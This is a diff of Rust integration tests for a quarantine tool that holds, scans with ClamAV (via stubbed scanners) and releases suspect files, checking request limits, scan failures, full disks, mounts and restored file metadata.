+fn a_request_that_came_during_the_run_is_not_kept_waiting() {
+    let r = Root::new("imm-during");
+    system(&r);
+    let held = filler("limbo held this");
+    let sha = sha_of(held.as_bytes());
+    r.write(&format!("/var/lib/limbo/state/exchange-held/{sha}"), &held);
+    r.write("/var/lib/heimdall/immunity-requests/a/inside", "");
+    r.write("/var/lib/heimdall/immunity-requests/b.json", format!(r#"{{"take_limbo":"{sha}"}}"#));
+    // ClamAV looks at the copy taken from Limbo: the request comes then, after the run has read the folder
+    r.tool("clamscan", "echo '{}' > /var/lib/heimdall/immunity-requests/during.json\n");
+    let o = r.run(&rust_bin(), &["immunity", "run-requests"], &Opts::default());
+    assert!(o.code == 0 && o.stdout.contains("taken from Limbo: "), "it ends by itself: {o:?}");
+    assert!(o.stderr.contains("1 in /var/lib/heimdall/immunity-requests could not be removed") && !o.stderr.contains("during"), "{o:?}");
+    assert!(r.host("/var/lib/heimdall/immunity-requests/during.json").exists(), "{o:?}");
+}
+
+/// HEI-97: the limits of one run, each refusal with its line; a flood is refused in one line and gone, once the requests of the
+/// run are carried out (HEI-113).
 #[test]
 fn a_flood_of_requests_is_refused_and_gone() {
     let r = Root::new("imm-flood");
@@ -1102,7 +1293,7 @@ fn a_flood_of_requests_is_refused_and_gone() {
     let root = Opts::default();
     let held = hold_each(&r, &["notes.txt", "tool.sh", "rule-me.bin"]);
     let req = |name: String, body: String| {
-        r.write(&format!("/var/lib/heimdall-requests/{name}"), body);
+        r.write(&format!("/var/lib/heimdall/immunity-requests/{name}"), body);
     };
     // each kind over its limit
     for n in 0..5 {
@@ -1120,16 +1311,598 @@ fn a_flood_of_requests_is_refused_and_gone() {
     assert_eq!((count("not taken from Limbo: "), count("one run takes 4 files from Limbo at most")), (4, 1), "{o:?}");
     assert_eq!((o.stdout.matches(" in Limbo: ").count(), count("one run takes 2 files apart in Limbo at most")), (2, 1), "{o:?}");
     assert_eq!(count("this run has sent "), 1, "the same file twice: {o:?}");
-    assert_eq!((count("not released: "), count("one run looks at 20 releases at most")), (20, 2), "{o:?}");
+    assert_eq!((count("not released: "), count("20 releases at a time at most")), (20, 2), "{o:?}");
     assert_eq!(lines.len(), 29, "{o:?}");
 
-    // far more than one run takes
-    for n in 0..300 {
+    // far more than one run takes: all that is over the limit is still there when ClamAV looks at what the first brings from Limbo
+    let limbo = filler("limbo held this");
+    let sha = sha_of(limbo.as_bytes());
+    r.write(&format!("/var/lib/limbo/state/exchange-held/{sha}"), &limbo);
+    r.tool("clamscan", &format!("ls /var/lib/heimdall/immunity-requests | wc -l > /left\n{CLAMSCAN}"));
+    req("a000.json".into(), format!(r#"{{"take_limbo":"{sha}"}}"#));
+    for n in 1..300 {
         req(format!("a{n:03}.json"), "{}".into());
     }
     let o = r.run(&rust_bin(), &["immunity", "run-requests"], &root);
+    assert!(o.stdout.contains("taken from Limbo: ") && r.read_str("/left") == "200\n", "{:?} {o:?}", r.read_str("/left"));
     let lines = refusals(&r, &o);
-    assert_eq!(lines[0], "200 more requests refused: one run takes 100 at most", "{o:?}");
-    assert_eq!(lines.iter().filter(|l| l.contains("asks for nothing")).count(), 100, "{o:?}");
-    assert_eq!(lines.len(), 101, "one line for all that was over the limit: {o:?}");
+    assert_eq!(lines.iter().filter(|l| l.contains("asks for nothing")).count(), 99, "{o:?}");
+    assert_eq!(lines[99..], ["200 more requests refused: one run takes 100 at most"], "one line for all that was over the limit: {o:?}");
+}
+
+/// HEI-113: who asked for a file back waits for no analysis: the releases of a run go first, whatever the names, and one that
+/// comes while something longer goes on is carried out meanwhile.
+#[test]
+fn a_release_waits_for_no_analysis() {
+    let r = Root::new("imm-release-first");
+    system(&r);
+    // a Sarina that takes the call and never answers
+    let mute = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+    sarina_config(&r, mute.local_addr().unwrap().port(), "auto");
+    seen_long_ago(&r, "{}", "/home/owner/Downloads/tool.sh");
+    seen_long_ago(&r, &r.read_str("/var/lib/heimdall-immunity/inventory.json"), "/home/owner/Downloads/rule-me.bin");
+    let held = hold_each(&r, &["notes.txt", "tool.sh", "rule-me.bin"]);
+    let req = |name: &str, what: &str, sha: &str| {
+        r.write("/data/request.json", format!(r#"{{"{what}":"{sha}"}}"#));
+        std::fs::rename(r.host("/data/request.json"), r.host(&format!("/var/lib/heimdall/immunity-requests/{name}"))).unwrap();
+    };
+    req("analyze-1.json", "analyze", &held[0]);
+    req("release-1000-1.json", "release_if_proven", &held[1]);
+    // as many as one run takes at a time, so what comes later is not counted with them
+    for n in 0..19 {
+        req(&format!("release-1000-2{n}.json"), "release_if_proven", &format!("{n:064x}"));
+    }
+    req("sarina-1.json", "sarina", &held[0]);
+    let (asked, back) = (std::cell::Cell::new(false), r.host("/home/owner/Downloads/rule-me.bin"));
+    let o = stopped(&r, "", || {
+        if !asked.get() && !waits(&r).contains(&"sarina-1.json".to_string()) {
+            assert!(!back.exists());
+            asked.set(true);
+            req("other.json", "analyze", &held[0]);
+            req("release-1000-3.json", "release_if_proven", &held[2]);
+        }
+        back.exists() && !waits(&r).contains(&"release-1000-3.json".to_string())
+    });
+    let at = |what: &str| o.stdout.find(what).unwrap_or_else(|| panic!("{what}: {o:?}"));
+    assert!(at("/home/owner/Downloads/tool.sh\n") < at("analysed /home/owner/Downloads/notes.txt in Limbo"), "{o:?}");
+    assert!(at("is asked about") > at("in Limbo") && !o.stdout.contains("Sarina's analysis"), "she still had not answered: {o:?}");
+    assert_eq!(waits(&r), ["other.json"], "the next run's: {o:?}");
+}
+
+/// HEI-113: while a run asks ClamAV about all files it had no answer about, a release of such a file is left alone and any other goes.
+/// From then on such a release is asked about by itself, and the releases of a run are counted anew.
+#[test]
+fn an_unscanned_release_waits_for_the_scan_of_the_run_and_no_longer() {
+    let r = Root::new("imm-after-scan");
+    system(&r);
+    let mute = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+    sarina_config(&r, mute.local_addr().unwrap().port(), "auto");
+    let of = |f: &str| format!("/home/owner/Downloads/{f}");
+    let (files, index) = (["notes.txt", "tool.sh", "rule-me.bin", "prog"], "/var/lib/heimdall-immunity/immunity.json");
+    let mut inventory = "{}".to_string();
+    for f in files {
+        seen_long_ago(&r, &inventory, &of(f));
+        inventory = r.read_str("/var/lib/heimdall-immunity/inventory.json");
+    }
+    let held = hold_each(&r, &files);
+    let unscanned = |shas: &[&String]| {
+        let mut es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str(index)).unwrap();
+        es.iter_mut().filter(|e| shas.iter().any(|sha| e["sha256"] == **sha)).for_each(|e| e["unscanned"] = true.into());
+        r.write(index, serde_json::to_vec(&es).unwrap());
+    };
+    let req = |name: &str, what: &str, sha: &str| {
+        r.write("/data/request.json", format!(r#"{{"{what}":"{sha}"}}"#));
+        std::fs::rename(r.host("/data/request.json"), r.host(&format!("/var/lib/heimdall/immunity-requests/{name}"))).unwrap();
+    };
+    let at_home = |f: &str| r.host(&of(f)).exists();
+    // (the index is written after the file: whoever changes it here before that loses it again)
+    let released = |sha: &str| {
+        let es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str(index)).unwrap_or_default();
+        es.iter().any(|e| e["sha256"] == *sha && e["status"] == "released")
+    };
+    let since = std::time::Instant::now();
+    let soon = || assert!(since.elapsed().as_secs() < 50, "nothing more happens");
+
+    // the scan takes as long as this wants it to
+    r.tool("clamscan", &format!(": > /scanning\nfor i in $(seq 400); do [ -e /go-on ] && break; sleep 0.1; done\n{CLAMSCAN}"));
+    unscanned(&[&held[0], &held[1]]);
+    req("analyze-1.json", "analyze", &held[0]);
+    req("sarina-1.json", "sarina", &held[0]);
+    let (step, asked) = (std::cell::Cell::new(0), |name: &str| !waits(&r).contains(&name.to_string()));
+    let o = stopped(&r, "", || {
+        soon();
+        match step.get() {
+            0 if r.host("/scanning").exists() => {
+                req("release-1000-1.json", "release_if_proven", &held[1]);
+                req("release-1000-2.json", "release_if_proven", &held[2]);
+                step.set(1);
+            }
+            // one that ClamAV was asked about before goes at once, the other is still where it was
+            1 if at_home("rule-me.bin") && asked("release-1000-2.json") => {
+                assert!(!asked("release-1000-1.json") && !at_home("tool.sh"));
+                r.write("/go-on", "");
+                step.set(2);
+            }
+            // the scan is over, and Sarina is asked: a file nobody has asked about yet is asked about by itself
+            2 if asked("sarina-1.json") && at_home("tool.sh") && released(&held[1]) => {
+                std::fs::remove_file(r.host("/.fake-calls")).unwrap();
+                unscanned(&[&held[3]]);
+                req("release-1000-3.json", "release_if_proven", &held[3]);
+                step.set(3);
+            }
+            3 if at_home("prog") && asked("release-1000-3.json") => return true,
+            _ => {}
+        }
+        false
+    });
+    assert!(!o.stdout.contains("Sarina's analysis") && !o.stderr.contains("not released"), "{o:?}");
+    assert_eq!(r.calls().lines().filter(|l| l.starts_with("clamscan ")).count(), 1, "{}", r.calls());
+
+    // fifteen before the scan and fifteen after it are not thirty at a time
+    r.tool("clamscan", CLAMSCAN);
+    r.write(&of("another"), filler("another file"));
+    seen_long_ago(&r, &r.read_str("/var/lib/heimdall-immunity/inventory.json"), &of("another"));
+    let another = hold_each(&r, &["another"]).remove(0);
+    unscanned(&[&another]);
+    for n in 10..25 {
+        req(&format!("release-1000-{n}.json"), "release_if_proven", &"0".repeat(64));
+        req(&format!("release-1001-{n}.json"), "release_if_proven", &another);
+    }
+    let o = r.run(&rust_bin(), &["immunity", "run-requests"], &Opts::default());
+    let said = refusals(&r, &o);
+    assert!(at_home("another") && said.len() == 29 && !said.iter().any(|l| l.contains("at a time at most")), "{o:?}");
+}
+
+/// HEI-119: files a containment put into quarantine without the time to ask ClamAV about them: the requests for their analysis
+/// ask it, about all of them at once.
+#[test]
+fn files_clamav_was_not_asked_about_are_scanned_with_their_analysis() {
+    let r = Root::new("imm-unscanned");
+    system(&r);
+    let held = hold_each(&r, &["notes.txt", "tool.sh", "evil.bin"]);
+    let index = "/var/lib/heimdall-immunity/immunity.json";
+    let entries = || -> Vec<serde_json::Value> { serde_json::from_str(&r.read_str(index)).unwrap() };
+    let mut es = entries();
+    for e in &mut es {
+        assert!(e.get("unscanned").is_none() && e.get("left_in_place").is_none(), "{e}");
+        e["unscanned"] = true.into();
+        // as a containment leaves them; one it could not move
+        e["source"] = "containment".into();
+        e["status"] = if e["sha256"] == *held[1] { "suspect" } else { "held" }.into();
+        e.as_object_mut().unwrap().remove("clamav");
+    }
+    r.write(index, serde_json::to_vec(&es).unwrap());
+    for (n, sha) in held.iter().enumerate() {
+        r.write(&format!("/var/lib/heimdall/immunity-requests/{n}.json"), format!(r#"{{"analyze":"{sha}"}}"#));
+    }
+    std::fs::remove_file(r.host("/.fake-calls")).unwrap();
+    let o = r.run(&rust_bin(), &["immunity", "run-requests"], &Opts::default());
+    assert_eq!(r.calls().lines().filter(|l| l.starts_with("clamscan ")).count(), 1, "{}", r.calls());
+    assert!(
+        o.stdout.contains("evil.bin: it knows it as Heimdall.Test.Evil\n") && o.stdout.contains("tool.sh: it does not know it\n"),
+        "{o:?}"
+    );
+    assert!(o.stdout.contains("analysed /home/owner/Downloads/tool.sh in Limbo"), "{o:?}");
+    assert_eq!(refusals(&r, &o), [format!(r#"request "2.json" refused: {} is reference, not held"#, held[2])]);
+    assert!(entries().iter().all(|e| e.get("unscanned").is_none()), "{:?}", entries());
+}
+
+/// HEI-113: a proof says that a file was there before, not what it is. One that a containment had no time to ask ClamAV about goes
+/// back after it was asked, all of them at once, and stays when ClamAV knows it.
+#[test]
+fn what_clamav_knows_does_not_go_back_with_a_proof() {
+    let r = Root::new("imm-unscanned-release");
+    system(&r);
+    let of = |f: &str| format!("/home/owner/Downloads/{f}");
+    let files = ["tool.sh", "evil.bin", "notes.txt"];
+    let mut inventory = "{}".to_string();
+    for f in files {
+        seen_long_ago(&r, &inventory, &of(f));
+        inventory = r.read_str("/var/lib/heimdall-immunity/inventory.json");
+    }
+    let held = hold_each(&r, &files);
+    let index = "/var/lib/heimdall-immunity/immunity.json";
+    let mut es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str(index)).unwrap();
+    for e in &mut es {
+        // notes.txt was asked about, the others not
+        if e["sha256"] != *held[2] {
+            e["unscanned"] = true.into();
+        }
+        e["source"] = "containment".into();
+        e["status"] = "held".into();
+        e.as_object_mut().unwrap().remove("clamav");
+    }
+    r.write(index, serde_json::to_vec(&es).unwrap());
+    for (n, sha) in held.iter().enumerate() {
+        let ask = |what: &str| r.write(&format!("/var/lib/heimdall/immunity-requests/{what}-{n}.json"), format!(r#"{{"{what}":"{sha}"}}"#));
+        r.write(&format!("/var/lib/heimdall/immunity-requests/release-1000-{n}.json"), format!(r#"{{"release_if_proven":"{sha}"}}"#));
+        ask("analyze");
+    }
+    std::fs::remove_file(r.host("/.fake-calls")).unwrap();
+    let o = r.run(&rust_bin(), &["immunity", "run-requests"], &Opts::default());
+    assert_eq!(r.calls().lines().filter(|l| l.starts_with("clamscan ")).count(), 1, "{}", r.calls());
+    let at = |what: &str| o.stdout.find(what).unwrap_or_else(|| panic!("{what}: {o:?}"));
+    let (back, asked) = (|f: &str| at(&format!("(Heimdall's inventory)): {}\n", of(f))), "asked ClamAV about");
+    assert!(back("notes.txt") < at(asked) && at(asked) < back("tool.sh"), "{o:?}");
+    assert!(r.host(&of("tool.sh")).exists() && r.host(&of("notes.txt")).exists() && !r.host(&of("evil.bin")).exists());
+    let said = refusals(&r, &o);
+    let known = format!("not released: {} ClamAV knows it as Heimdall.Test.Evil: it stays", held[1]);
+    assert!(said.contains(&known) && !said.iter().any(|l| l.contains("no proof")), "{said:?}");
+    // asked for by hand, or as a containment ends: the same
+    es.iter_mut().filter(|e| e["sha256"] == *held[1]).for_each(|e| e["unscanned"] = true.into());
+    es.retain(|e| e["sha256"] == *held[1]);
+    r.write(index, serde_json::to_vec(&es).unwrap());
+    let o = r.run(&rust_bin(), &["immunity", "release-if-proven", &held[1]], &Opts::default());
+    let stays = "it was there before, but ClamAV knows it as Heimdall.Test.Evil: it stays";
+    assert!(o.code == 1 && o.stderr.contains(stays) && !r.host(&of("evil.bin")).exists(), "{o:?}");
+}
+
+/// HEI-124: a file on an overlay (where a file's numbers depend on who is asked) goes like any other; one that is a mount of its
+/// own cannot, and that is said, its copy kept.
+#[test]
+fn files_on_other_file_systems_are_held_or_it_is_said() {
+    let r = Root::new("imm-mounts");
+    system(&r);
+    r.write("/data/low/below", filler("in the lower folder"));
+    r.write("/data/one", filler("a mount of its own"));
+    r.write("/opt/over/x", "");
+    r.write("/opt/one", "");
+    let setup = "D=\"$R/data/$(ls \"$R/data\" | wc -l)\"; mkdir -p \"$D/up\" \"$D/work\"\n\
+                 mount -t overlay -o \"lowerdir=$R/data/low,upperdir=$D/up,workdir=$D/work\" none \"$R/opt/over\"\n\
+                 echo \"written there, long enough to be kept as a sample of sixty-four bytes\" > \"$R/opt/over/above\"\n\
+                 mount --bind \"$R/data/one\" \"$R/opt/one\"\n";
+    let hold =
+        |file: &str| r.run(&rust_bin(), &["immunity", "hold", "--reason", "odd", file], &Opts { setup: setup.into(), ..Opts::default() });
+    let o = hold("/opt/over/below");
+    assert!(o.code == 0 && o.stderr.is_empty(), "{o:?}");
+    // (the mark that hides the lower file)
+    use std::os::unix::fs::FileTypeExt;
+    assert!(std::fs::symlink_metadata(r.host("/data/2/up/below")).unwrap().file_type().is_char_device());
+    let o = hold("/opt/over/above");
+    assert!(o.code == 0 && std::fs::read_dir(r.host("/data/3/up")).unwrap().count() == 0, "{o:?}");
+    let o = hold("/opt/one");
+    assert_eq!(o.code, 1, "{o:?}");
+    let busy = "remove /opt/one: device or resource busy";
+    assert_eq!(o.stderr, format!("heimdalld immunity: kept, but the original could not be moved: {busy}\n"));
+    let l = r.run(&rust_bin(), &["immunity", "list"], &Opts::default());
+    assert!(l.stdout.contains(&format!("/opt/one: odd (not moved: {busy})")), "{l:?}");
+}
+
+/// Finding 6 of the check of HEI-119: only an answer about the very file is one. A scanner that fails or is killed leaves the entry
+/// unscanned, the line says why, and the next analysis or run asks again, about every file there is without an answer.
+#[test]
+fn no_answer_of_clamav_is_no_answer() {
+    let r = Root::new("imm-no-answer");
+    system(&r);
+    let index = "/var/lib/heimdall-immunity/immunity.json";
+    let unscanned = || {
+        let es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str(index)).unwrap();
+        es.iter().filter(|e| e.get("unscanned").is_some()).count()
+    };
+    let immunity = |args: &[&str]| r.run(&rust_bin(), &[&["immunity"][..], args].concat(), &Opts::default());
+    // it fails, it is killed, it ends as if all were well
+    let fails = [
+        ("notes.txt", "echo 'LibClamAV Error: no signatures here' >&2\nexit 2\n", "no signatures here"),
+        ("evil.bin", "kill -KILL $$\n", "it did not start, or was killed"),
+        ("tool.sh", "exit 0\n", "it said nothing about it (exit status 0)"),
+    ];
+    let mut held = Vec::new();
+    for (f, scanner, why) in fails {
+        r.tool("clamscan", scanner);
+        let file = format!("/home/owner/Downloads/{f}");
+        held.push(sha_of(&r.read(&file).unwrap()));
+        let o = immunity(&["hold", "--reason", "odd", &file]);
+        assert!(o.code == 0 && r.read(&file).is_none(), "{o:?}");
+        assert!(
+            o.stderr.contains("held, but ClamAV gave no answer about it (its analysis asks again): ") && o.stderr.contains(why),
+            "{o:?}"
+        );
+    }
+    assert_eq!(unscanned(), 3);
+    no_requests(&r);
+    let ask = || r.write("/var/lib/heimdall/immunity-requests/a.json", format!(r#"{{"analyze":"{}"}}"#, held[0]));
+    ask();
+    let o = immunity(&["run-requests"]);
+    assert!(o.stderr.contains("ClamAV gave no answer about every file: ") && o.stderr.contains("(and 2 more files)"), "{o:?}");
+    assert_eq!((o.stdout.matches(": no answer; the next run asks again").count(), unscanned()), (3, 3), "{o:?}");
+    // by hand: the one that is analysed
+    r.tool("clamscan", CLAMSCAN);
+    let o = immunity(&["analyze", &held[2]]);
+    assert!(o.stdout.contains("tool.sh: it does not know it") && unscanned() == 2, "{o:?}");
+    no_requests(&r);
+    ask();
+    let o = immunity(&["run-requests"]);
+    assert!(o.stdout.contains("evil.bin: it knows it as Heimdall.Test.Evil") && o.stderr.is_empty() && unscanned() == 0, "{o:?}");
+}
+
+/// Finding 6: what protects the owner is asked about first, and not in one run with a stranger's file, which can be made to stop
+/// ClamAV; and each run's answers are written before the next begins. What was taken from a Limbo guest is a stranger's too (HEI-124).
+#[test]
+fn the_owners_files_are_asked_about_first() {
+    the_owners_files_come_before("uid", 1002.into());
+    the_owners_files_come_before("source", "limbo".into());
+}
+
+fn the_owners_files_come_before(field: &str, of_a_stranger: serde_json::Value) {
+    let r = Root::new("imm-first");
+    system(&r);
+    let held = hold_each(&r, &["notes.txt", "tool.sh", "evil.bin"]);
+    let index = "/var/lib/heimdall-immunity/immunity.json";
+    let mut es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str(index)).unwrap();
+    for e in &mut es {
+        (e["unscanned"], e["status"]) = (true.into(), "held".into());
+        e.as_object_mut().unwrap().remove("clamav");
+        if e["sha256"] == *held[0] {
+            e[field] = of_a_stranger.clone();
+        }
+    }
+    // (the index has the newest first)
+    es.sort_by_key(|e| e[field] != of_a_stranger);
+    r.write(index, serde_json::to_vec(&es).unwrap());
+    r.write("/var/lib/heimdall/immunity-requests/a.json", format!(r#"{{"analyze":"{}"}}"#, held[0]));
+    let (begin, scan) = ("n=$(ls / | grep -c '^seen-')\ncp /var/lib/heimdall-immunity/immunity.json /seen-$n\n", CLAMSCAN);
+    r.tool("clamscan", &format!("{begin}[ $n = 0 ] || kill -KILL $$\n{scan}"));
+    let o = r.run(&rust_bin(), &["immunity", "run-requests"], &Opts::default());
+    assert!(o.stdout.contains("tool.sh: it does not know it") && o.stdout.contains("notes.txt: no answer"), "{o:?}");
+    let open = |p: &str| -> Vec<String> {
+        let es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str(p)).unwrap();
+        es.iter().filter(|e| e.get("unscanned").is_some()).map(|e| e["sha256"].as_str().unwrap().to_string()).collect()
+    };
+    assert_eq!((open("/seen-0").len(), open("/seen-1"), open(index)), (3, vec![held[0].clone()], vec![held[0].clone()]), "{o:?}");
+    assert!(r.read("/seen-2").is_none(), "{o:?}");
+}
+
+/// Findings 6, 9 and 12: no room for what ClamAV looks at is no answer either, and what does fit is asked about; a sample that does
+/// not fit is not left behind in half.
+#[test]
+fn a_full_disk_leaves_no_half_sample_and_no_false_answer() {
+    let r = Root::new("imm-full");
+    system(&r);
+    // (compressible: they fit in the store, not in /tmp)
+    for (f, n) in [("one", 60_000), ("two", 60_000), ("large", 300_000)] {
+        r.write(&format!("/home/owner/Downloads/{f}"), f.repeat(n / f.len()));
+    }
+    let held = hold_each(&r, &["one", "two", "large"]);
+    let index = "/var/lib/heimdall-immunity/immunity.json";
+    let mut es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str(index)).unwrap();
+    es.iter_mut().for_each(|e| e["unscanned"] = true.into());
+    r.write(index, serde_json::to_vec(&es).unwrap());
+    r.write("/var/lib/heimdall/immunity-requests/a.json", format!(r#"{{"analyze":"{}"}}"#, held[2]));
+    let small = |at: &str| Opts { setup: format!("mount -t tmpfs -o size=100k none \"$R{at}\"\n"), ..Opts::default() };
+    let o = r.run(&rust_bin(), &["immunity", "run-requests"], &small("/tmp"));
+    for told in ["one: it does not know it", "two: it does not know it", "large: no answer; the next run asks again"] {
+        assert!(o.stdout.contains(told), "{told}: {o:?}");
+    }
+    assert!(o.stderr.contains("no space left on device"), "{o:?}");
+
+    let mut noise = Vec::new();
+    std::fs::File::open("/dev/urandom").unwrap().take(300_000).read_to_end(&mut noise).unwrap();
+    r.write("/home/owner/Downloads/noise", &noise);
+    r.mkdir("/data/store", 0o750);
+    let mut o = small("/data/store");
+    o.setup += "trap 'ls -A \"$R/data/store/samples\" > \"$R/left\"' EXIT\n\
+                chroot \"$R\" /usr/bin/env HEIMDALL_IMMUNITY_DIR=/data/store /usr/bin/heimdalld immunity hold --reason odd /home/owner/Downloads/noise\n";
+    let o = r.run(&rust_bin(), &["immunity", "list"], &o);
+    assert!(o.code == 1 && o.stderr.contains("no space left on device"), "{o:?}");
+    assert!(r.read_str("/left").is_empty() && r.read("/home/owner/Downloads/noise").as_ref() == Some(&noise), "{:?}", r.read_str("/left"));
+
+    // no room for a folder in /tmp: the file is held all the same, one from Limbo is taken, and neither counts as looked at
+    let none = Opts { setup: "mount -t tmpfs -o nr_inodes=1 none \"$R/tmp\"\n".into(), ..Opts::default() };
+    let limbo = filler("a file Limbo held");
+    let sha = sha_of(limbo.as_bytes());
+    r.write(&format!("/var/lib/limbo/state/exchange-held/{sha}"), &limbo);
+    no_requests(&r);
+    r.write("/var/lib/heimdall/immunity-requests/a.json", format!(r#"{{"take_limbo":"{sha}"}}"#));
+    let o = r.run(&rust_bin(), &["immunity", "run-requests"], &none);
+    assert!(o.stdout.contains(&format!("taken from Limbo: suspect {sha}")) && o.stderr.contains("gave no answer about"), "{o:?}");
+    let o = r.run(&rust_bin(), &["immunity", "hold", "--reason", "odd", "/home/owner/Downloads/noise"], &none);
+    assert!(o.code == 0 && r.read("/home/owner/Downloads/noise").is_none(), "{o:?}");
+    assert!(o.stderr.contains("ClamAV gave no answer about it (its analysis asks again): mkdirtemp "), "{o:?}");
+    let es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str(index)).unwrap();
+    for sha in [&sha, &sha_of(&noise)] {
+        assert!(es.iter().any(|e| e["sha256"] == **sha && e["unscanned"] == true), "{es:?}");
+    }
+}
+
+/// Finding 12: a proven file about which ClamAV gives no answer stays, with the reason and the command that puts it back all the
+/// same. Where there is no ClamAV the proof is enough.
+#[test]
+fn a_proof_is_enough_only_where_there_is_no_clamav() {
+    let r = Root::new("imm-proof");
+    system(&r);
+    let (file, other) = ("/home/owner/Downloads/tool.sh", "/home/owner/Downloads/notes.txt");
+    seen_long_ago(&r, "{}", file);
+    seen_long_ago(&r, &r.read_str("/var/lib/heimdall-immunity/inventory.json"), other);
+    r.tool("clamscan", "exit 2\n");
+    let before = r.read(file).unwrap();
+    let held = hold_each(&r, &["tool.sh", "notes.txt"]);
+    let sha = &held[0];
+    let immunity = |args: &[&str], o: &Opts| r.run(&rust_bin(), &[&["immunity"][..], args].concat(), o);
+    let o = immunity(&["release-if-proven", sha], &Opts::default());
+    let by_hand = format!("it stays; sudo heimdalld immunity release {} puts it back all the same", &sha[..12]);
+    assert!(o.code == 1 && o.stderr.contains("but ClamAV gave no answer about it (") && o.stderr.contains(&by_hand), "{o:?}");
+    assert!(r.read(file).is_none());
+    // by a request the same
+    let ask = |sha: &str, o: &Opts| {
+        r.write("/var/lib/heimdall/immunity-requests/release-1000-1.json", format!(r#"{{"release_if_proven":"{sha}"}}"#));
+        immunity(&["run-requests"], o)
+    };
+    let o = ask(sha, &Opts::default());
+    let said = refusals(&r, &o);
+    let not_released = format!("not released: {sha} it was there before, but ClamAV gave no answer about it (");
+    assert!(said.iter().any(|l| l.starts_with(&not_released) && l.ends_with(&by_hand)), "{o:?}");
+    assert!(r.read(file).is_none() && !o.stdout.contains("released ("), "{o:?}");
+    let none = Opts { env: vec![("PATH".into(), "/nonexistent".into())], ..Opts::default() };
+    let o = immunity(&["release-if-proven", sha], &none);
+    assert!(o.code == 0 && r.read(file).as_ref() == Some(&before), "{o:?}");
+    let o = ask(&held[1], &none);
+    assert!(o.stdout.contains(&format!("(Heimdall's inventory)): {other}\n")) && r.read(other).is_some(), "{o:?}");
+}
+
+/// Finding 5: an entry somebody was stopped at removing the file of says so only while that very file is there.
+#[test]
+fn a_list_says_nothing_untrue_of_a_file_that_is_gone() {
+    let r = Root::new("imm-settle");
+    system(&r);
+    hold_each(&r, &["notes.txt", "tool.sh"]);
+    let (index, notes) = ("/var/lib/heimdall-immunity/immunity.json", "/home/owner/Downloads/notes.txt");
+    let halfway = "its removal was not finished: it may still be there";
+    let mut es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str(index)).unwrap();
+    es.iter_mut().for_each(|e| e["left_in_place"] = halfway.into());
+    r.write(index, serde_json::to_vec(&es).unwrap());
+    r.write(notes, filler("notes about chmod and /etc/passwd"));
+    let list = || r.run(&rust_bin(), &["immunity", "list"], &Opts::default());
+    let o = list();
+    assert!(o.stdout.matches(halfway).count() == 1 && o.stdout.contains(&format!("notes.txt: odd ({halfway})")), "{o:?}");
+    std::fs::remove_file(r.host(notes)).unwrap();
+    let o = list();
+    assert!(!o.stdout.contains(halfway) && !r.read_str(index).contains("left_in_place"), "{o:?}");
+}
+
+/// HEI-124: each place of a held content goes back as it was, with its own owner, mode and time. One where something is by now is
+/// named, with the reason; the others go all the same, and it can be released again. An entry from before has the first one's for all.
+#[test]
+fn each_copy_goes_back_as_it_was() {
+    let r = Root::new("imm-copies");
+    system(&r);
+    let (tool, copy, system_s) = ("/home/owner/Downloads/tool.sh", "/home/owner/Downloads/copy.sh", "/opt/app/tool");
+    let content = r.read(tool).unwrap();
+    r.write_mode(system_s, &content, 0o644);
+    let index = "/var/lib/heimdall-immunity/immunity.json";
+    let immunity = |args: &[&str], o: &Opts| r.run(&rust_bin(), &[&["immunity"][..], args].concat(), o);
+    let mine = Opts { setup: setup() + "touch -d '2026-01-05 03:04:05.5' \"$R/opt/app/tool\"\n", ..Opts::default() };
+    assert_eq!(immunity(&["list"], &mine).code, 0);
+    let was = |p: &str| {
+        let m = std::fs::metadata(r.host(p)).unwrap();
+        (m.uid(), m.gid(), m.mode() & 0o7777, m.mtime(), m.mtime_nsec())
+    };
+    let before = [tool, copy, system_s].map(was);
+    assert!(before[0].0 != before[2].0 && before[0].2 != before[1].2 && before[1].3 != before[2].3, "{before:?}");
+    let hold = |places: &[&str]| {
+        for p in places {
+            let o = immunity(&["hold", "--reason", "odd", p], &Opts::default());
+            assert!(o.code == 0 && r.read(p).is_none(), "{o:?}");
+        }
+    };
+    hold(&[tool, copy, system_s]);
+    let sha = sha_of(&content);
+    // something else is where the first one was
+    r.sh(&format!("printf 'in the way' > \"$R{tool}\""));
+    let o = immunity(&["release", &sha], &Opts::default());
+    assert_eq!((o.code, o.stdout.as_str()), (1, format!("released: {copy}\nreleased: {system_s}\n").as_str()), "{o:?}");
+    let left = format!("open {tool}: file exists (if something is there now, move it away first)\n");
+    assert!(o.stderr.starts_with(&format!("heimdalld immunity: {tool}: ")) && o.stderr.ends_with(&left), "{o:?}");
+    assert!(o.stderr.lines().count() == 1 && r.read_str(tool) == "in the way", "{o:?}");
+    assert_eq!([copy, system_s].map(was), [before[1], before[2]]);
+    r.sh(&format!("rm \"$R{tool}\""));
+    let o = immunity(&["release", &sha], &Opts::default());
+    assert_eq!((o.code, o.stdout, o.stderr), (0, format!("released: {tool}\n"), String::new()));
+    assert_eq!([tool, copy, system_s].map(was), before);
+
+    std::fs::remove_file(r.host(index)).unwrap();
+    hold(&[tool, copy]);
+    let mut es: Vec<serde_json::Value> = serde_json::from_str(&r.read_str(index)).unwrap();
+    assert_eq!(es[0].as_object_mut().unwrap().remove("copies_as").unwrap().as_array().unwrap().len(), 1, "{es:?}");
+    r.write(index, serde_json::to_vec(&es).unwrap());
+    let o = immunity(&["release", &sha], &Opts::default());
+    assert_eq!(o.code, 0, "{o:?}");
+    assert_eq!([tool, copy].map(was), [before[0]; 2]);
+}
+
+/// HEI-124: most of ClamAV's time goes into its signatures, so the end of a containment asks it about all proven files at once.
+#[test]
+fn a_release_from_containment_asks_clamav_once() {
+    let r = Root::new("imm-contain-release");
+    system(&r);
+    let of = |f: &str| format!("/home/owner/Downloads/{f}");
+    let files = ["notes.txt", "tool.sh", "evil.bin", "rule-me.bin"];
+    let mut inventory = "{}".to_string();
+    for f in &files[..3] {
+        seen_long_ago(&r, &inventory, &of(f));
